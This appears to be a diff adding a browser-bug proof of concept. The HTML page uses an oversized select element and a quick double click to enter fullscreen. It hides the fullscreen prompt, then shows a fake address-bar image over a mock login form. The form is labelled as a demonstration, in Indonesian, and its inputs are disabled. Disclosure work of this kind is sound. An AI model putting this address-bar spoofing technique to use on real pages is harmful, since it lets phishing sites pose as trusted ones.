@@ -1,0 +1,70 @@
+
+<style>
+    body { margin: 0; padding: 0; overflow-x: hidden; overflow-y: hidden; }
+    select { height: 9999px; width: 9999px; font-size: 9em; }
+    #selectElement option { background-color: #7136c8; color: #fff; }
+    :fullscreen.demo-ready #selectElement { position: fixed; right: 16px; bottom: 16px; z-index: 2; width: 180px; height: 44px; font-size: 16px; opacity: 1 !important; }
+</style>
+
+<script>
+    function fillSelect() {
+        var fragment = document.createDocumentFragment();
+        for (var i = 3; i <= 3; i++) {
+            var option = document.createElement('option');
+            option.innerText = "optionw" + i;
+            fragment.appendChild(option);
+        }
+        selectElement.appendChild(fragment);
+    }
+    function spoof() {
+        window.requestAnimationFrame(fillSelect);
+        document.documentElement.requestFullscreen();
+        selectElement.style.opacity = '0';
+    }
+</script>
+<h1>klik 2 time quickly on top area</h1>
+<select id="selectElement" onclick="spoof()">
+    <option id="optionElement">Test</option>
+</select>
+
+<style>
+    #demo { display: none; position: fixed; inset: 0; z-index: 1; overflow: auto; background: #202124; color: #e8eaed; font-family: system-ui, sans-serif; }
+    :fullscreen.demo-ready #demo { display: block; }
+    #demo img { display: block; width: 100%; height: auto; }
+    #demo main { display: grid; place-items: center; padding: 40px 16px; }
+    #demo .card { width: min(100%, 360px); box-sizing: border-box; padding: 32px; border: 1px solid #5f6368; border-radius: 8px; }
+    #demo h1 { font-size: 24px; font-weight: 400; }
+    #demo label { display: block; margin: 18px 0 6px; }
+    #demo input { box-sizing: border-box; width: 100%; padding: 12px; border: 1px solid #5f6368; border-radius: 4px; background: transparent; color: #e8eaed; }
+    #demo button { margin-top: 24px; padding: 10px 24px; }
+</style>
+
+<div id="demo">
+    <img src="omnibox.png" alt="Gambar contoh bilah browser">
+    <main><div class="card">
+        <h1>Contoh halaman login</h1>
+        <p>Tampilan demonstrasi saja.</p>
+        <label for="username">Email</label>
+        <input id="username" type="text" placeholder="Contoh email" disabled>
+        <label for="password">Kata sandi</label>
+        <input id="password" type="password" placeholder="Contoh kata sandi" disabled>
+        <button type="button" disabled>Masuk</button>
+    </div></main>
+</div>
+<script>
+    let demoTimer;
+    document.addEventListener('fullscreenchange', function () {
+        clearTimeout(demoTimer);
+        document.documentElement.classList.remove('demo-ready');
+        if (document.fullscreenElement) {
+            demoTimer = setTimeout(function () {
+                if (document.fullscreenElement) document.documentElement.classList.add('demo-ready');
+            }, 5500);
+        } else {
+            selectElement.style.opacity = '';
+        }
+    });
+    selectElement.addEventListener('click', function (event) {
+        if (document.documentElement.classList.contains('demo-ready')) event.stopImmediatePropagation();
+    }, true);
+</script>
